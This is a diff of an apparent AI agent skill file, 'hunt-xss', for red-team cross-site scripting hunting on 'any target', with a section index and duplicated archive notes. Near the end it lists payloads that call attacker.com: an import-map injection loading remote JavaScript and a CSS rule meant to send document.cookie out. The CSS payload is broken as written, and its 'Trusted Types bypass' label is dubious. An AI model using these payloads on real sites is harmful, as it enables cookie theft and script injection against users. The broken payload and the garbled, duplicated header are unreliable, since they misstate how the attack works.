@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-xss/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-xss/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-xss
 description: "Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target."
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [xss, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-xss`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-xss/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-xss`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-xss/…')`，不要相对 `references/legacy/` 解析。
 
@@ -489,3 +494,24 @@ All 3 tests verify the skill is properly structured and ready for use.
 CSP bypass via import map injection: `<script type="importmap">{"imports":{"app":"https://attacker.com/evil.js"}}</script>`
 Trusted Types bypass via CSS exfiltration: `<style>@import url('https://attacker.com/?'+document.cookie);</style>`
 Framework sinks: React `dangerouslySetInnerHTML`, Vue `v-html`, Angular `[innerHTML]`, Svelte `{@html}`
+
+## 壳层新增（2026-11-21 同步）
+
+> 完整原文（含完整 CVE 表 / 变体矩阵 / 命令全集）：`skill_view(name='hunt-xss', file_path='references/full.md')`
+<!-- split-index -->
+## Section index
+- [When to Use](references/split-01-when-to-use.md)
+- [Crown Jewel Targets](references/split-02-crown-jewel-targets.md)
+- [OOB-Or-It-Didn't-Happen Gate (Blind / Stored XSS)](references/split-03-oob-or-it-didn-t-happen-gate-blind-store.md)
+- [Attack Surface Signals](references/split-04-attack-surface-signals.md)
+- [Step-by-Step Hunting Methodology](references/split-05-step-by-step-hunting-methodology.md)
+- [Payload & Detection Patterns](references/split-06-payload-detection-patterns.md)
+- [Common Root Causes](references/split-07-common-root-causes.md)
+- [Bypass Techniques](references/split-08-bypass-techniques.md)
+- [XSS Tips & Tricks](references/split-09-xss-tips-tricks.md)
+- [Gate 0 Validation](references/split-10-gate-0-validation.md)
+- [Real Impact Examples](references/split-11-real-impact-examples.md)
+- [Chains & Compositions (Senior Hunting)](references/split-12-chains-compositions-senior-hunting.md)
+- [Verification](references/split-13-verification.md)
+- [Pitfalls](references/split-14-pitfalls.md)
+- [Related Skills & Chains](references/split-15-related-skills-chains.md)
